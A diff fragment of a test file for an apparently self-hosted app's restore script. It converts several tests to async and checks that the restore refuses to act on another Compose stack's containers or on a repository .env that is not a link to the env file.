@@ -2305,9 +2315,9 @@ describe("a Compose project that another stack on this host uses", () => {
     expect(composeCalls(callsFile).filter((call) => call.args[1] !== "version")).toEqual([]);
   });
 
-  it("is refused when a container of the project does not say which directory it came from", () => {
+  it("is refused when a container of the project does not say which directory it came from", async () => {
     const fixture = otherStackFixture();
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { projectContainers: [["nextcloud-app-1", null]] }),
       CONFAB_PROJECT: "nextcloud",
     });
@@ -2316,11 +2326,11 @@ describe("a Compose project that another stack on this host uses", () => {
     expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(REAL_COMPOSE_YAML);
   });
 
-  it("is this install's when its containers came from this checkout, reached through any link", () => {
+  it("is this install's when its containers came from this checkout, reached through any link", async () => {
     const fixture = buildSnapshotFixture();
     const link = path.join(fixture.root, "checkout-link");
     fs.symlinkSync(fixture.fakeRepoRoot, link);
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, {
         projectContainers: [
           ["confab-workerd-1", fixture.fakeRepoRoot],
@@ -2332,13 +2342,13 @@ describe("a Compose project that another stack on this host uses", () => {
   });
 });
 
-describe("a repository .env that is not a link to the env file", () => {
-  it("stops the restore before any file is written, so binds kept there cannot be lost silently", () => {
+describe.concurrent("a repository .env that is not a link to the env file", () => {
+  it("stops the restore before any file is written, so binds kept there cannot be lost silently", async () => {
     const fixture = buildSnapshotFixture();
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, ".env"), "CONFAB_HTTP_BIND=127.0.0.1\nCONFAB_HTTPS_BIND=127.0.0.1\n");
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
     const callsFile = path.join(fixture.root, "compose-calls.jsonl");
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }) });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/\.env exists but is not a link to the env file/);
     // The fixture's env file lives outside the repository, so the fix is described, not scripted.
@@ -2348,10 +2358,10 @@ describe("a repository .env that is not a link to the env file", () => {
     expect(fs.existsSync(callsFile)).toBe(false);
   });
 
-  it("lets the restore go on when .env links to the env file", () => {
+  it("lets the restore go on when .env links to the env file", async () => {
     const fixture = buildSnapshotFixture();
     fs.symlinkSync(fixture.envTarget, path.join(fixture.fakeRepoRoot, ".env"));
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).toMatch(CREATE_REACHED);
   });
 });
